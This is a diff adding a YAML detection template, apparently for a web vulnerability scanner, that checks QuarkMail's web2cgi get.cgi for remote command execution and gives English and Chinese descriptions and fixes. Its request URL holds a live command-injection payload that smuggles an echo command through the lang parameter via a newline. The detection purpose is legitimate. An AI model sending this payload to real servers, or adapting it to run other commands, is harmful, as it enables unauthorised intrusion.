@@ -1,0 +1,53 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-quarkmail-web2cgi-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/cgi-bin/web2cgi/get.cgi?lang=%0Aecho%09%60echo%20608c5255daf7cf0%22%22%27%27d2c930fb1fe6377b9%60&dir=foo"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "lang 参数换行注入命令，回显固定串 md5"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: "608c5255daf7cf0d2c930fb1fe6377b9"
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 86
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: []
+Tags: [rce, cgi]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "QuarkMail web2cgi 远程命令执行"
+    Description: |
+      QuarkMail 邮件系统 /cgi-bin/web2cgi/get.cgi 的 lang 参数未过滤，可通过换行符 %0A 向底层脚本注入任意命令。
+      判定依据：注入命令回显固定字符串的 md5 值 608c5255daf7cf0d2c930fb1fe6377b9；该哈希不可能出现在正常响应中，命中即证明命令已被执行。
+    Solution: |
+      升级 QuarkMail；对 lang/dir 参数做白名单校验；限制 cgi-bin 执行权限。
+  en:
+    Name: "QuarkMail web2cgi Remote Command Execution"
+    Description: |
+      The lang parameter of /cgi-bin/web2cgi/get.cgi in QuarkMail is unsanitized; a %0A newline injects arbitrary commands into the underlying script.
+      Detection: the injected command echoes the md5 of a fixed string, 608c5255daf7cf0d2c930fb1fe6377b9, which cannot appear in normal responses — a hit proves execution.
+    Solution: |
+      Upgrade QuarkMail; whitelist lang/dir; restrict cgi-bin execution.
